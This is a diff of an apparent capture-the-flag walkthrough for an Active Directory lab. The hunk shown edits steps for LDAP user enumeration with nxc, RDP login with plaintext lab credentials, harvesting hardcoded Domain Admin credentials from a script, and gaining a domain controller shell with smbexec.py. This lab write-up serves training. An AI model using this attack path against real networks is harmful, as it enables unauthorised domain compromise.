@@ -110,13 +110,15 @@ john --show kerberoastables.txt
 ```bash
 nxc ldap ad.thm.local -u 'cody_roy' -p 'MKO)mko0' --users | grep "LDAP" | awk '{print \$5}' | grep -v "Share" | grep -v "Permissions" | grep -v -- "---" > users.txt
 ```
-
-
 ### 4. Lateral Movement & Domain Admin Access (RDP to Domain Admin)
-Log into the target machine via RDP using `xFreeRDP` with `JERRI_LANCASTER`'s credentials:
+Install `xFreeRDP` (if not already installed) and log into the target machine via RDP using `jerri_lancaster`'s credentials:
 ```bash
-xfreerdp /u:JERRI_LANCASTER /p:'lovinlife!' /v:<TARGET_IP>
+apt install freerdp3-x11
+xfreerdp /v:ad.thm.local /u:'jerri_lancaster' /p:'lovinlife!' /dynamic-resolution /clipboard /cert:ignore
 ```
+
+
+
 * Inside the system, inspect `C:\Scripts\syncer.ps1` to uncover hardcoded credentials for the Domain Admin `SANFORD_DAUGHERTY` (`RESET_ASAP123`).
 * Finally, use `smbexec.py` to obtain an administrative shell on the Domain Controller and retrieve the root flag:
 
